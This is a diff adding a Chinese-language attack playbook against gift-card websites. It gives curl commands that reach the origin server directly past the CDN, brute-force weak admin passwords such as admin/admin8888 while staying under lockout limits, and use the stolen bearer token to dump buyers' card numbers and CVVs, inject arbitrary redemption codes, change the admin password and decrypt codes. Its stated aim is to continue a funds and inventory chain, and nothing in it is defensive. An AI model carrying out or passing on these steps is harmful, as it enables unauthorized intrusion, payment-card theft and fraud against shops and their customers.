@@ -1,0 +1,63 @@
+# 礼卡站 /admin 后台弱凭据 → Bearer token 接管管理面
+
+## 一、前置条件 / 指纹
+- 目标：礼卡/兑换卡站点，Next.js 前端 + 前置代理（Cloudflare 或自建，源站 :3000 通常同后端）。
+- 登录页 URL 恒为 `/admin/login`；页面 HTML 引用 `/app/admin/login/page-<hash>.js`（Next.js App Router chunk）。
+- 从该 chunk 里 grep 可确定登录契约：
+ - 登录端点：`POST /api/admin/auth/login`，请求体 JSON `{"username":"...","password":"..."}`
+ - 成功后：`localStorage.setItem('admin_token', token)`；后续请求头 `Authorization: Bearer <token>`
+- 无关卡：无验证码、无失败锁定（实测连发 12 次失败仅回 401，未锁用户/未出 429）。
+
+## 一.1、入口选择（重要，第三次复现修正）
+- **优先直连源站 IP:3000**：`http://<源站IP>:3000`。域名走 443 可能被目标主动 TLS RST，80/8080 可能全 502；此时 IP:3000 是唯一稳定入口。
+- 需出网代理时：`curl -x http://127.0.0.1:7890 ...`（或按环境实际代理端口）。
+- 判定入口可用：`curl -s -x http://127.0.0.1:7890 -o /dev/null -w '%{http_code}\n' http://<IP>:3000/admin/login` 应 200。
+
+## 二、复现命令（curl）
+```bash
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0 Safari/537.36'
+# 优先直连源站 IP:3000；或 BASE='https://www.<域名>'
+BASE='http://203.0.113.164:3000'
+PROXY='-x http://127.0.0.1:7890' # 不需要代理时置空
+
+# 0) 确认入口与登录契约（可选）
+curl -s $PROXY -A "$UA" "$BASE/admin/login" | grep -oE 'app/admin/login/page-[^"]+\.js'
+
+# 1) 弱凭据尝试（命中即停；先打最可能的一组）
+curl -s $PROXY -A "$UA" -X POST "$BASE/api/admin/auth/login" \
+ -H 'Content-Type: application/json' \
+ -d '{"username":"admin","password":"admin8888"}'
+# 命中回显：200 {"success":true,"message":"管理员登录成功","data":{"username":"admin","token":"YWRtaW46..."}}
+
+# 2) 用 token 验证会话
+TOKEN='<上一步 data.token>'
+curl -s $PROXY -A "$UA" "$BASE/api/admin/auth/check" -H "Authorization: Bearer $TOKEN"
+# 200 {"success":true,"data":{"authenticated":true,"username":"admin"}}
+
+# 3) 读敏感管理面（订单 PII / 网关配置）
+curl -s $PROXY -A "$UA" "$BASE/api/admin/stats" -H "Authorization: Bearer $TOKEN"
+# 200，recentOrders[].cardInfo 含 cardNumber/cardHolder/cvv 等买家支付卡 PII
+curl -s $PROXY -A "$UA" "$BASE/api/admin/settings/payment" -H "Authorization: Bearer $TOKEN"
+```
+
+## 三、判据
+- 登录成功唯一判据：HTTP 200 且 body `success=true` 且 `data.token` 非空。
+- 会话有效：`/api/admin/auth/check` 回 `authenticated=true` 且 username 与登录一致。
+- 管理面真实可写/可读：带 token 的 `/api/admin/settings/*`、`/api/admin/stats`、`/api/admin/keys` 返回 200 真实数据（非 401）。
+- 必带负控：同账号打 `admin/admin`、`admin/123456`、`admin/admin123`、`admin/<品牌词>` 等，均应 401 AUTH_FAILED，才能判定是弱凭据验证而非"任意口令放行"。
+
+## 四、拿到 token 后的可用面（续接资金/库存链路）
+- `GET /api/admin/stats`：订单列表 + 买家支付卡 PAN/CVV PII。
+- `POST /api/admin/keys`：按 skuId 写任意码入库（实测零鉴权亦可写）。
+- `PUT /api/admin/auth/password`：改管理员口令（先备份原口令，别把自己锁出去）。
+- 商品/面额/库存管理接口（改 SKU、stockCount）。
+- `POST /api/vault/reveal`：凭 orderId 服务端解密返明文码（门禁仅看「订单已支付」）。
+- 库存陷阱：`/api/admin/stats` 可能谎报 `availableKeysCount`，实际全 SOLD/LOCKED、SKU stockCount=0 → 有 token 但前台成不了单；此时只能靠 `POST /api/admin/keys` 自行灌码，但不代表能真实到账资金。
+
+## 五、失败常见原因
+- 域名 443 直接 TLS RST / 80、8080 全 502：改用源站 `IP:3000` 直连；需要时经 `-x http://127.0.0.1:7890`。
+- 401 AUTH_FAILED：口令不在字典里，扩大候选（品牌词+888/8888/123456、站点名+年份）；保持 ≤15 组避免风控。
+- 挑战页/5xx：换正常浏览器 UA、去掉可疑头、降低频率；必要时解析源站 IP 直连并带 Host 头。
+- 200 但 token 为空 / success=false：账号不存在或字段名不同（按前端 chunk 字段名核对）。
+- check 接口 401：token 未带 `Bearer ` 前缀，或请求头被前置代理过滤。
+- 代付/提现「接口成功」不等于到账：注意 `gatewayMode=strict_simulation` 表示网关为模拟模式，接口成功仅是状态流转，须以真实资金落地/链上到账为准。
